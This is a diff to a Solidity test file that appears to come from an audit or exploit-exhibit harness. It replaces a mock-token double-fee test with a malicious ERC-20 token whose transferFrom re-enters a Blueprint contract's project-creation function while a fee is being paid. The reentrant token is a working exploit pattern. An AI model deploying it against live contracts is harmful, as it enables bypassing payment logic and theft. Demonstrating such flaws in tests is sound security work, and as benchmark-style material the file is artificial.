@@ -1,50 +1,95 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
+
+interface IBlueprint_205_L14_r1 {
+    function createProjectIDAndDeploymentRequest(
+        bytes32 projectId,
+        string memory base64Proposal,
+        string memory serverURL
+    ) external returns (bytes32);
+}
+
+contract MaliciousToken_205_L14_r1 {
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+    uint256 public totalSupply;
+    IBlueprint_205_L14_r1 public blueprint;
+    bytes32 public projectId;
+    string public base64Proposal;
+    string public serverURL2;
+    bool public reentered;
+
+    constructor(IBlueprint_205_L14_r1 _blueprint) {
+        blueprint = _blueprint;
+    }
+
+    function mint(address to, uint256 amount) public {
+        balanceOf[to] += amount;
+        totalSupply += amount;
+    }
+
+    function approve(address spender, uint256 amount) public returns (bool) {
+        allowance[msg.sender][spender] = amount;
+        return true;
+    }
+
+    function transfer(address to, uint256 amount) public returns (bool) {
+        balanceOf[msg.sender] -= amount;
+        balanceOf[to] += amount;
+        return true;
+    }
+
+    function transferFrom(address from, address to, uint256 amount) public returns (bool) {
+        require(balanceOf[from] >= amount, "balance");
+        require(allowance[from][msg.sender] >= amount, "allowance");
+        balanceOf[from] -= amount;
+        balanceOf[to] += amount;
+        allowance[from][msg.sender] -= amount;
+        if (!reentered) {
+            reentered = true;
+            blueprint.createProjectIDAndDeploymentRequest(projectId, base64Proposal, serverURL2);
+        }
+        return true;
+    }
+
+    function setAttackParams(bytes32 _projectId, string memory _base64Proposal, string memory _serverURL2) public {
+        projectId = _projectId;
+        base64Proposal = _base64Proposal;
+        serverURL2 = _serverURL2;
+    }
+}
 
 contract Exploit_205_L14_r1 is ExhibitHarness {
-    function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xCAFE);
+    MaliciousToken_205_L14_r1 token;
+    address attacker = address(0xBEEF);
+    bytes32 projectId = bytes32(uint256(1));
+    string base64Proposal = "proposal";
+    string serverURL = "url1";
+    string serverURL2 = "url2";
 
-        _victim(victim);
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
+
+        token = new MaliciousToken_205_L14_r1(IBlueprint_205_L14_r1(address(blueprint)));
+        blueprint.addPaymentAddress(address(token));
+        blueprint.setCreateAgentTokenCost(address(token), 100e18);
+
+        token.mint(attacker, 1000e18);
+        vm.prank(attacker);
+        token.approve(address(blueprint), 1000e18);
+
+        token.setAttackParams(projectId, base64Proposal, serverURL2);
+
+        _victim(attacker);
         _attacker(attacker);
         _protocol(address(blueprint));
-        _impact("token_decimals", 18);
+        _measureToken(address(token));
 
-        uint256 fee = 1;
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), fee);
+        vm.prank(attacker);
+        blueprint.createAgentWithToken(projectId, base64Proposal, address(0), serverURL, address(token));
 
-        mockToken.mint(victim, 100);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        bytes32 pid = bytes32(uint256(1));
-        string memory proposal = "proposal";
-        string memory url1 = "https://one.example";
-        string memory url2 = "https://two.example";
-
-        uint256 balBefore = mockToken.balanceOf(victim);
-
-        vm.prank(victim);
-        blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
-
-        vm.prank(victim);
-        (bool ok, ) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "createAgentWithToken(bytes32,string,address,string,address)",
-                pid,
-                proposal,
-                address(0),
-                url2,
-                address(mockToken)
-            )
-        );
-
-        assertTrue(ok, "second request did not succeed");
-        assertEq(mockToken.balanceOf(victim), balBefore - 2 * fee, "both fees were not charged");
+        assertEq(token.balanceOf(attacker), 900e18, "attacker should lose fee");
     }
 }
